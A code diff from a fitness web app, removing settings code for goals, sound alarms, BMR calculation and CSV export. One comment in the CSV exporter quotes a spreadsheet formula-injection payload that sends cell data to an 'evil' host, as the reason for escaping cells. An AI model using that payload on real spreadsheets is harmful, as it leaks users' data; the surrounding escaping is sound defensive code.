-window.toggleGoal = (id) => {
-  const cur = goalsOf(state.profile);
-  const next = cur.includes(id) ? cur.filter((x) => x !== id) : [...cur, id];
-  if (!next.length) { toast('Keep at least one goal.'); return; }
-  setGoals(next);
-  _refreshGoals(id);
-};
-window.rebuildForGoals = () => {
-  const p = state.program, pr = state.profile, goals = goalsOf(pr);
-  const before = { phaseWorkouts: p.phaseWorkouts, targets: p.targets, profile: p.profile };
-  p.phaseWorkouts = buildPhaseWorkouts(pr.equipment || 'full_gym', pr.level || 'intermediate', goals, p.splitDays);
-  p.targets = buildTargets(goals);
-  p.profile = { ...p.profile, goals, goal: goals[0] };
-  save(); _refreshGoals();
-  toast('Workouts updated for your goals.', { action: { label: 'Undo', fn: () => { Object.assign(state.program, before); save(); _refreshGoals(); } } });
-};
-
-window.saveRestSetting = (val) => {
-  state.settings.restSeconds = parseInt(val);
-  save();
-};
-
-window.setProgression = (val) => {
-  state.settings.progression = ['double','linear','greyskull','none'].includes(val) ? val : 'double';
-  save();
-};
-
-// ── SOUND AND ALARMS ──
-const _IPHONE = /iP(hone|ad|od)/.test(navigator.userAgent) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
-// Warm-ups, and every exercise the person has said more, less or never to.
-function _choicesCardHTML() {
-  const on = state.settings?.autoWarmup !== false;
-  const rows = Object.entries(state.exPrefs || {}).filter(([id]) => EXERCISES[id]).sort((a, b) => a[1].localeCompare(b[1]) || EXERCISES[a[0]].name.localeCompare(EXERCISES[b[0]].name));
-  const say = { more: 'More often', less: 'Less often', never: 'Never' };
-  return `<div class="card mb24 snd-card" id="choices-card" style="margin-bottom:24px">
-  <div class="sec-head">Building your workouts</div>
-  <div class="snd-row"><div><div class="snd-name">Add warm-up sets</div><div class="snd-note">Lighter sets before your first heavy lift for each muscle</div></div><button class="switch" role="switch" aria-checked="${on}" aria-label="Add warm-up sets" onclick="setAutoWarmup(${!on})"><i></i></button></div>
-  <div class="snd-row"><div><div class="snd-name">Let check-ins change my sets</div><div class="snd-note">After a workout you say how much it was; your plan gets a set more or fewer</div></div><button class="switch" role="switch" aria-checked="${state.settings?.autoSets !== false}" aria-label="Let check-ins change my sets" onclick="setAutoSets(${state.settings?.autoSets === false})"><i></i></button></div>
-  <div class="snd-row is-stack"><div><div class="snd-name">Exercise choices</div><div class="snd-note">${rows.length ? 'What you asked to see more, less or never.' : 'Open any exercise and choose More, Less or Never under “Suggest this”.'}</div></div>
-  ${rows.map(([id, v]) => `<div class="pref-row"><button class="sec-link" onclick="openExDetail('${id}')">${EXERCISES[id].name}</button><span>${say[v]}</span><button class="btn btn-secondary btn-sm" onclick="choiceReset('${id}')" aria-label="Back to normal: ${EXERCISES[id].name}">Reset</button></div>`).join('')}</div>
-</div>`;
-}
-const _redrawChoices = () => { const el = document.getElementById('choices-card'); if (el) el.outerHTML = _choicesCardHTML(); };
-window.setAutoWarmup = (v) => { state.settings.autoWarmup = !!v; save(); cue('select'); _redrawChoices(); };
-window.setAutoSets = (v) => { state.settings.autoSets = !!v; save(); cue('select'); _redrawChoices(); };
-window.choiceReset = (id) => { setExPref(id, null); _redrawChoices(); };
-
-function _soundCardHTML() {
-  const S = state.settings || {}, on = S.sound !== false, buzz = S.haptics !== false;
-  const row = (name, note, ctl, stack) => `<div class="snd-row${stack ? ' is-stack' : ''}"><div><div class="snd-name">${name}</div>${note ? `<div class="snd-note">${note}</div>` : ''}</div>${ctl}</div>`;
-  const sw = (key, val, label) => `<button class="switch" role="switch" aria-checked="${val}" aria-label="${label}" onclick="setSound('${key}', ${!val})"><i></i></button>`;
-  const pick = (key, opts, label) => `<div class="snd-chips" role="group" aria-label="${label}">${opts.map(([v, t]) => `<button class="seg-btn${setting(key) === v ? ' active' : ''}" aria-pressed="${setting(key) === v}" onclick="setSound('${key}', '${v}')">${t}</button>`).join('')}</div>`;
-  return `
-<div class="card mb24" id="sound-card" style="margin-bottom:24px">
-  <div class="sec-head">Sound and alarms</div>
-  ${row('Sound', '', sw('sound', on, 'Sound'))}
-  ${on ? `
-  ${row('Volume', 'On top of your phone’s own volume', `<input type="range" class="snd-range" min="10" max="100" step="5" value="${setting('volume')}" aria-label="Volume" oninput="setVolume(this.value)" onchange="setVolume(this.value, true)">`)}
-  ${row('Alarm', 'At the end of a rest or a timer. Tap one to hear it.', pick('alarm', Object.entries(ALARMS).map(([k, a]) => [k, a.name]), 'Alarm sound'), true)}
-  ${row('Ring', '', pick('repeat', [['once', 'Once'], ['three', '3 times'], ['until', 'Until I tap']], 'How often the alarm rings'), true)}
-  ${row('3-2-1 countdown', 'Three pips before every change', sw('countdown', setting('countdown'), '3-2-1 countdown'))}
-  ${row('Say what’s next', 'Your next set after a rest, and work or rest on timers', sw('voice', setting('voice'), 'Say what is next'))}
-  ${canRingSilent() ? row('Ring on silent', 'Plays with the silent switch on. It may pause your music.', sw('ringSilent', setting('ringSilent'), 'Ring on silent')) : ''}` : ''}
-  ${row('Flash the screen', 'A signal you can see from the bench', sw('flash', setting('flash'), 'Flash the screen'))}
-  ${row('Vibration', _IPHONE ? 'iPhones only allow this for websites up to iOS 26.4, so newer ones stay still' : '', sw('haptics', buzz, 'Vibration'))}
-  ${buzz && !_IPHONE ? row('Strength', '', pick('hapticLevel', [['normal', 'Normal'], ['strong', 'Strong']], 'Vibration strength')) : ''}
-  ${row('Rest alerts', 'A notification when a rest ends and another app is open', `<button class="switch" role="switch" aria-checked="${!!S.restNotify}" aria-label="Rest alerts" onclick="toggleRestNotify()"><i></i></button>`)}
-  <p class="snd-foot">${_IPHONE ? 'A locked iPhone pauses every website, so keep the screen on while you rest. A workout or a timer keeps it on for you.' : 'Alarms still ring with another app open. A workout or a timer keeps the screen on for you.'}</p>
-</div>`;
-}
-const _soundRedraw = () => {
-  const el = document.getElementById('sound-card');
-  if (!el) return;
-  const at = document.activeElement?.getAttribute('aria-label'), text = document.activeElement?.textContent;
-  el.outerHTML = _soundCardHTML();
-  [...document.querySelectorAll('#sound-card button')].find((b) => (at ? b.getAttribute('aria-label') === at : b.textContent === text))?.focus({ preventScroll: true });
-};
-window.setSound = (key, val) => {
-  if (!['sound', 'alarm', 'repeat', 'countdown', 'voice', 'ringSilent', 'flash', 'haptics', 'hapticLevel'].includes(key)) return;
-  state.settings[key] = val;
-  save(); applyAudioSettings(); hush();
-  _soundRedraw();
-  // Every choice answers in kind, so nobody has to start a timer to try it.
-  if (key === 'alarm' || key === 'flash' && val) ring();
-  else if (key === 'voice' && val) speak('Next: Bench Press, set 3');
-  else if (key === 'haptics' && val || key === 'hapticLevel') cue('alarm');
-  else if (key === 'countdown' && val) [0, 1, 2].forEach((i) => setTimeout(() => cue('tick'), i * 400));
-  else if (key !== 'sound' || val) cue('setDone');
-};
-window.setVolume = (v, done) => { state.settings.volume = Math.min(100, Math.max(10, +v || 80)); applyAudioSettings(); if (done) { save(); cue('go'); } };
-
-window.toggleRestNotify = async () => {
-  const turningOn = !state.settings.restNotify;
-  if (turningOn) {
-    const perm = await requestNotifyPermission();
-    if (perm !== 'granted') {
-      toast(perm !== 'unsupported' ? 'Notifications are blocked for this site. Allow them in your browser settings, then try again.'
-        : _IPHONE ? 'Add Fitness Forge to your Home Screen first. iPhones only allow notifications from there.' : 'This browser does not support notifications.');
-      return;
-    }
-  }
-  state.settings.restNotify = turningOn;
-  save();
-  _soundRedraw();
-};
-
-window.saveBMR = () => {
-  const ft       = parseInt(document.getElementById('pf-ft')?.value)       || 0;
-  const inches   = parseInt(document.getElementById('pf-in')?.value)       || 0;
-  const age      = parseInt(document.getElementById('pf-age')?.value)      || 0;
-  const sex      = document.getElementById('pf-sex')?.value;
-  const activity = document.getElementById('pf-activity')?.value;
-  // Bodyweight lives here too: someone who skipped it during onboarding had
-  // no way to set it, and the button reported "BMR: null · TDEE: null".
-  const wRaw     = parseFloat(document.getElementById('pf-weight')?.value);
-  const weight   = wRaw ? Math.round(toStoredWeight(wRaw)) : 0;
-
-  if (!ft || !age || !sex || !activity || !weight) {
-    toast('Please fill in height, bodyweight, age, sex, and activity level', { type: 'danger' });
-    return;
-  }
-  if (weight < 60 || weight > 700 || age < 13 || age > 100 || ft < 3 || ft > 8 || inches < 0 || inches > 11) {
-    toast('Those numbers look off — check height, bodyweight and age', { type: 'danger' });
-    return;
-  }
-
-  const heightCm = Math.round((ft * 12 + inches) * 2.54);
-  const patches  = { heightFt: ft, heightIn: inches, height: heightCm, age, sex, activityLevel: activity, weight };
-  const tmpProfile = { ...state.profile, ...patches };
-  const bmr  = calcBMR(tmpProfile);
-  const tdee = calcTDEE(bmr, activity);
-  const macros = state.profile ? calcMacros(tdee, goalsOf(state.profile), weight, { ...state.profile, weight }) : null;
-
-  updateProfile({ ...patches, bmr, tdee, ...(macros || {}) });
-
-  const btn = document.querySelector('[onclick="saveBMR()"]');
-  if (btn) {
-    btn.textContent = `✓ Saved! BMR: ${bmr} · TDEE: ${tdee}`;
-    btn.style.background = 'var(--forge-green)';
-    btn.style.color = 'var(--bg)';
-    setTimeout(() => {
-      btn.textContent = 'Calculate & Save BMR/TDEE';
-      btn.style.background = '';
-      btn.style.color = '';
-      const el = document.getElementById('page-settings');
-      if (el) el.innerHTML = renderSettings();
-    }, 2000);
-  }
-};
-
-window.exportCSV = (type) => {
-  // The LOCAL calendar day a timestamp falls on. Slicing the ISO string gives
-  // the UTC day, so an 11pm weigh-in in California exported as tomorrow.
-  const localDay = (v) => {
-    const s = String(v || '');
-    if (/^\d{4}-\d{2}-\d{2}$/.test(s)) return s;
-    const t = Date.parse(s);
-    if (!Number.isFinite(t)) return s.slice(0, 10);
-    const d = new Date(t);
-    return `${d.getFullYear()}-${String(d.getMonth() + 1).padStart(2, '0')}-${String(d.getDate()).padStart(2, '0')}`;
-  };
-  const exporters = {
-    food: () => {
-      const rows = [['Date','Meal','Name','Calories','Protein','Carbs','Fat']];
-      state.nutritionLog.forEach(day => {
-        (day.entries || []).forEach(e => {
-          rows.push([day.date, e.meal || '', e.name || '', e.calories || 0, e.protein || 0, e.carbs || 0, e.fat || 0]);
-        });
-      });
-      return rows;
-    },
-    sleep: () => {
-      const rows = [['Date','Bedtime','WakeTime','Duration(h)','Quality','Score','Notes']];
-      state.sleepLog.forEach(e => {
-        rows.push([e.date, e.bedtime, e.wakeTime, e.durationHours, e.quality, e.score, e.notes || '']);
-      });
-      return rows;
-    },
-    body: () => {
-      // Canonical units (lbs, inches), labelled, so a re-import or a
-      // spreadsheet never has to guess which unit a number was in.
-      const M = ['chest','waist','hips','leftArm','rightArm','leftThigh','neck'];
-      const rows = [['Date','Weight(lbs)','BodyFat(%)', ...M.map((m) => `${m}(in)`), 'Notes']];
-      state.bodyLog.forEach(e => {
-        rows.push([localDay(e.date), e.weight ?? '', e.bodyFatPct ?? '',
-          ...M.map((m) => e.measurements?.[m] ?? ''), e.notes || '']);
-      });
-      return rows;
-    },
-    metrics: () => {
-      const rows = [['Date','Metric','Value','Unit']];
-      state.metricLog.forEach(e => {
-        const d = state.metricDefs[e.metric];
-        if (d) rows.push([localDay(e.date), d.name, e.value, d.unit]);
-      });
-      return rows;
-    },
-    activity: () => {
-      const rows = [['Date','Type','Duration(min)','Intensity','Calories','Distance','HR','Notes']];
-      state.activityLog.forEach(e => {
-        rows.push([e.date, e.type, e.durationMin, e.intensity, e.calories, e.distance ? `${e.distance} mi` : '', e.hr || '', e.notes || '']);
-      });
-      return rows;
-    },
-  };
-  const rows = exporters[type]?.();
-  if (!rows || rows.length <= 1) { toast('No data to export yet', { type: 'danger' }); return; }
-  // Quoting is not enough on its own: Excel and Sheets still evaluate a cell
-  // whose text begins with =, +, - or @, so an exported note of
-  // `=HYPERLINK("http://evil/?"&A1)` runs when the file is opened. Prefixing a
-  // single quote makes the spreadsheet treat it as text. Notes are the user's
-  // own, but they can also arrive from an imported backup or a third-party CSV.
-  const csvCell = (c) => {
-    const v = String(c ?? '');
-    const safe = /^[=+\-@\t\r]/.test(v) ? `'${v}` : v;
-    return `"${safe.replace(/"/g, '""')}"`;
-  };
-  const csv  = rows.map(r => r.map(csvCell).join(',')).join('\n');
-  const blob = new Blob([csv], { type: 'text/csv' });
-  deliver(blob, `fitness-forge-${type}-${localDateStr()}.csv`);
-};
 
 // Reduce a restored backup to the shape this app writes. Unknown top-level
 // keys are dropped rather than carried along: `__proto__`, `constructor` and
@@ -984,7 +496,7 @@ const BACKUP_KEYS = [
   // writes — so restoring a backup silently dropped the whole fasting history,
   // any fast in progress, HIIT progress and the Overload rotation.
   'fastingLog', 'activeFast', 'hiitState', 'overloadState',
-  'exPrefs', 'exNotes', 'exRest', 'savedWorkouts', 'recoveryAdj', 'eased', 'myPlans', 'easyWeek', 'gear', 'coach',
+  'exPrefs', 'exNotes', 'exRest', 'savedWorkouts', 'recoveryAdj', 'eased', 'myPlans', 'easyWeek', 'gear', 'coach', 'play',
 ];
 function sanitizeBackup(parsed) {
   const out = {};
@@ -1036,4 +548,3 @@ window.importData = (evt) => {
 let _restoring = null;
 window.restoreGo = () => { if (_restoring) window.restoreText(_restoring); };
 
-window.resetAsk = () => sheet({ id: 'reset-ask', title: 'Delete everything?', body: '<p>Every workout, measurement, note and photo on this device goes, with the copies kept of them. A backup file you saved somewhere else is not touched.</p>', foot: '<button class="btn btn-danger btn-lg w100" onclick="closeSheet(\'reset-ask\');resetProgram()">Delete everything</button>' });
